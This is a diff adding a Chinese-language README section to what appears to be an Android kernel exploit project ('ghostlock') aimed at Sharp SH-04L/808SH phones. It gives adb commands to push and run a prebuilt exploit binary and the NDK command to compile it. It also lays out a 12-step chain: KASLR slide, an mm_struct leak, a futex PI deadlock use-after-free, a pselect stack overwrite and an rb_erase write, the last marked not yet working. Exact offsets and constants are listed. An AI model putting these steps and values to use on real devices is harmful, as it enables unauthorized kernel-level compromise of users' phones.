@@ -77,6 +77,80 @@
 
 ---
 
+## 🚀 完整利用：怎么跑
+
+### 文件
+
+| 路径 | 内容 |
+|---|---|
+| **`bin/ghostlock_arm64`** | **编译好的 aarch64 可执行文件**（152 KB），直接可推设备运行 |
+| `exploit/src/` | 完整源码（24 个文件，含 KernelSnitch 修复、pselect 载体、零写形状） |
+| `docs/06-ghostlock-mechanism.md` | 14 节完整技术档案：机制、每一次实测、被推翻的假设 |
+| `docs/05-kernelsnitch-fix.md` | KernelSnitch 修复记录（8 个 bug） |
+| `tools/find_kallsyms.py` | 从裸 `Image` 手工解析 kallsyms |
+| `leak/` | CVE-2022-25664 泄漏工具 |
+
+### 运行
+
+```bash
+adb push bin/ghostlock_arm64 /data/local/tmp/
+adb shell chmod 755 /data/local/tmp/ghostlock_arm64
+
+# 只验证 mm_struct 泄漏（安全，不触发 PI、不写内核）
+adb shell 'cd /data/local/tmp && ./ghostlock_arm64 --leak-only'
+
+# 完整 exploit
+adb shell 'cd /data/local/tmp && IMAGE_DELTA=-0x800 PSELECT_SHIFT=-6 ./ghostlock_arm64'
+```
+
+### 自己编译
+
+```bash
+CC=~/android-ndk/android-ndk-r25c/toolchains/llvm/prebuilt/linux-x86_64/bin/aarch64-linux-android30-clang
+
+$CC -O2 -w -Isrc/core -Isrc/devices \
+  -DTARGET_CONFIG_H=\"sh04l/target.h\" -DUSE_SENDMSG_CARRIER=1 \
+  -fPIE -pie -pthread \
+  src/core/main.c src/core/util.c src/core/slide.c src/core/fops.c \
+  src/core/pipe_physrw.c src/core/root.c src/core/miniadb.c \
+  src/core/umh_root.c src/core/sendmsg_carrier.c \
+  src/core/kstack.c src/core/slide_kgsl.c src/core/ghostlock_uaf.c \
+  -o ghostlock
+```
+
+### 利用链的 12 个环节
+
+| # | 环节 | 实现 | 状态 |
+|--:|:--|:--|:--:|
+| 1 | KASLR slide | `fit_slide_self()`，锚点 `el0_svc+0x14`（`0x3c94`） | ✅ |
+| 2 | `mm_struct` 泄漏 | KernelSnitch，窗口 256 GiB、步长 `0x380`、`order=3` | ✅ |
+| 3 | 页地址 | `slab_base = mm & ~0x7fff` | ✅ |
+| 4 | 页内容 | `prepare_skb_payload()` 填 `fake_lock`/`fake_task`/`fake_w0` | ✅ |
+| 5 | 死锁三角 | waiter 持 `f_pi_chain` / owner 持 `f_pi_target` 并阻塞 / waiter 等 `f_wait` | ✅ |
+| 6 | 双方阻塞确认 | 轮询 `/proc/self/task/<tid>/stat` 到 `S` | ✅ |
+| 7 | `-EDEADLK` | `FUTEX_CMP_REQUEUE_PI` → `ret=-1 errno=35` | ✅ |
+| 8 | 悬空指针 | `remove_waiter` 清错 `current`；`ret≠0` 跳过 `unqueue_me_pi` | ✅ |
+| 9 | 载体定位 | `rt_waiter = T-0x260`（反汇编 `sys_futex 0x70` + `do_futex 0x1F0`） | ✅ |
+| 10 | 栈覆盖 | `pselect` 的 `fd_set`，`PSELECT_SHIFT=-6` | ✅ `success=1` |
+| 11 | 链触发 | `sched_setattr(waiter_tid)` → `ret=0` | ✅ |
+| 12 | **`rb_erase` 写** | **未触发** | ❌ |
+
+**1~11 全部实测通过并记录在案，第 12 环是当前唯一的缺口。**
+
+### 关键常量（改代码时最容易踩的）
+
+| 项 | 值 | 说明 |
+|:--|:--|:--|
+| `SH04L_IMAGE_DELTA` | `-0x800` | 808SH 与 SH-04L 的符号差 |
+| `MM_STRUCT_SZ` | `0x380` | `ALIGN(0x370, L1_CACHE_BYTES=128)` |
+| KernelSnitch 窗口 | 256 GiB | `memstart` 随机化可达 250 GiB |
+| `rt_waiter` 偏移 | `T-0x260` | 反汇编算出，非 `T-0x190` |
+| `PSELECT_SHIFT` | `-6` | `lock` 在 word 7，`13-6=7` |
+| `rt_mutex_waiter` 布局 | `tree_entry 0x00 / pi_tree 0x18 / task 0x30 / lock 0x38 / prio 0x40` | |
+
+
+---
+
 ## 🧠 整体思路
 
 ```mermaid
